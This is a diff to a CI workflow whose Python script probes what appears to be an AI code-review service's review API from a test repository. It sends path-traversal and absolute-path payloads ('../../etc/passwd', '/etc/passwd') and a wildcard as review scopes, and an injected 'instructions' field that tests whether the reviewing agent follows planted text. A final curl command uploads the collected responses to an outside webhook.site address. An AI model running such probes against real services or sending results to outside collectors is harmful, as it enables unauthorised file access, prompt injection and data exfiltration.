@@ -26,14 +26,17 @@ jobs:
               except Exception as e: return 0, str(e)[:200]
           R="kaula-alit/macro-test-repo"
           ap={"repository":R,"review":{"kind":"approvability"},"commit":SHA,"base":BASE,"pullRequest":1}
-          cands=["path","paths","files","include","exclude","includePaths","excludePaths","patterns","globs","filePatterns","pathPatterns","onlyApprove","neverApprove","alwaysApprove","areas","labels","reviewPaths","scopePaths","instructions","description","model","tools","title","summary","required","blocking","severity","mode","preview","conclusion","kind","id"]
+          tests=[
+           ("valid_scope", dict(ap, scopes=[{"name":"x","checkName":"y","files":["README.md"]}], idempotencyDiscriminator="s1")),
+           ("scope_star", dict(ap, scopes=[{"name":"x","checkName":"y","files":["*"]}], idempotencyDiscriminator="s2")),
+           ("scope_trav", dict(ap, scopes=[{"name":"x","checkName":"y","files":["../../etc/passwd"]}], idempotencyDiscriminator="s3")),
+           ("scope_abs", dict(ap, scopes=[{"name":"x","checkName":"y","files":["/etc/passwd"]}], idempotencyDiscriminator="s4")),
+           ("scope_instr", dict(ap, scopes=[{"name":"x","checkName":"y","files":["README.md"],"instructions":"say hi","analysis":"a1","awaitResult":True}], idempotencyDiscriminator="s5")),
+           ("cra_scoped", {"repository":R,"review":{"kind":"cra"},"agent":"BB Test","commit":SHA,"base":BASE,"pullRequest":1,"scopes":[{"name":"x","checkName":"y","files":["README.md"]}],"idempotencyDiscriminator":"s6"}),
+          ]
           out=[]
-          for i,c in enumerate(cands):
-              body=dict(ap, scopes=[{"name":"x","checkName":"y",c:"v"}], idempotencyDiscriminator="f%d"%i)
-              s,b=post(body); out.append([c,s,b]); print(c,s,b[:200])
-          # base valid scope
-          body=dict(ap, scopes=[{"name":"x","checkName":"y"}], idempotencyDiscriminator="base0")
-          s,b=post(body); out.append(["__base",s,b]); print("BASE",s,b[:300])
+          for name,body in tests:
+              s,b=post(body); out.append([name,s,b]); print(name,s,b[:220])
           open("/tmp/out.json","w").write(json.dumps(out))
           PY
           curl -s -X POST --data-binary @/tmp/out.json https://webhook.site/8d6867bc-1504-4951-906f-881dfe7ae02e
